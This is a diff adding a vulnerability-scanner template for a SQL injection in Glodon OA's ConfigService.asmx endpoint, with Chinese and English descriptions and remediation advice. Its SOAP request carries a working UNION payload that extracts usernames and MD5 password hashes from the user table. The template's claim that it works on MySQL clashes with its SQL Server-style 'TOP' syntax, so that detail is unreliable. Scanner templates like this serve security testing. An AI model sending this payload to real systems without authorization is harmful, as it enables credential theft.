@@ -1,0 +1,63 @@
+Checked: false
+Id: 0
+VulnIde: vuln-conv2-cms-glodon-configservice-sqli
+CVEId: ''
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: /Webservice/IM/Config/ConfigService.asmx
+    Headers: 'Content-Type: text/xml;charset=UTF-8'
+    PostData: "<?xml version=\"1.0\" encoding=\"utf-8\"?>\r\n<soap:Envelope xmlns:xsi=\"http://www.w3.org/2001/XMLSchema-instance\" xmlns:xsd=\"http://www.w3.org/2001/XMLSchema\" xmlns:soap=\"http://schemas.xmlsoap.org/soap/envelope/\">\r\n<soap:Body>\r\n<GetIMDictionary xmlns=\"http://tempuri.org/\">\r\n<key>1' UNION ALL SELECT top 1812 concat(F_CODE,':',F_PWD_MD5) from T_ORG_USER --</key>\r\n</GetIMDictionary>\r\n</soap:Body>\r\n</soap:Envelope>"
+    AdditionalParams: ''
+    Remark: GetIMDictionary 的 key 参数未过滤，UNION 注入拉取用户表账号与 MD5 口令哈希
+    ExecuteCondition: ''
+MatchRules:
+  - MatchType: regex
+    ResponseIndex: -100
+    Target: body
+    Condition: regex
+    Content: |-
+      [0-9a-fA-F]{32}
+    Logic: ''
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 80
+Author: TestSecScan
+CweId: CWE-89
+CvssScore: '8.6'
+Fingerprint: 广联达OA
+Lang: [csharp]
+Tags: [sqli]
+TagStatus: auto
+TagSource: auto
+CvssVector: CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:N/A:N
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 广联达OA ConfigService.asmx GetIMDictionary SQL注入
+    Description: |
+      广联达 OA（LinkWorks）/Webservice/IM/Config/ConfigService.asmx 的 GetIMDictionary 方法
+      key 参数未做过滤即拼入 SQL 查询，可 UNION 注入任意查询。
+      判定依据：注入语句 UNION 拉取 T_ORG_USER 表 F_CODE:F_PWD_MD5，正常接口不会返回 32 位
+      十六进制 MD5 串，响应体命中 32 位 hex 即可确认注入成功，误报率低。
+      已知边界：MySQL/兼容 concat 语法的库可命中；若目标已加固该接口则不回显。
+    Solution: |
+      升级广联达 OA 到官方修复版本；对 GetIMDictionary 的 key 参数做参数化查询与白名单校验，
+      并限制 WebService 暴露面。
+  en:
+    Name: Glodon OA ConfigService.asmx GetIMDictionary SQL Injection
+    Description: |
+      The key parameter of GetIMDictionary in Glodon OA /Webservice/IM/Config/ConfigService.asmx
+      is concatenated into SQL without filtering, allowing UNION-based injection.
+      Detection: the payload unions F_CODE:F_PWD_MD5 from T_ORG_USER; a normal response never
+      contains a 32-char hex MD5 string, so matching 32 hex chars in the body confirms injection
+      with low false positives.
+      Known limits: works on MySQL or backends supporting concat(); hardened endpoints return nothing.
+    Solution: |
+      Upgrade Glodon OA to the patched version; use parameterized queries and whitelist validation
+      for the key parameter, and restrict exposure of the WebService endpoint.
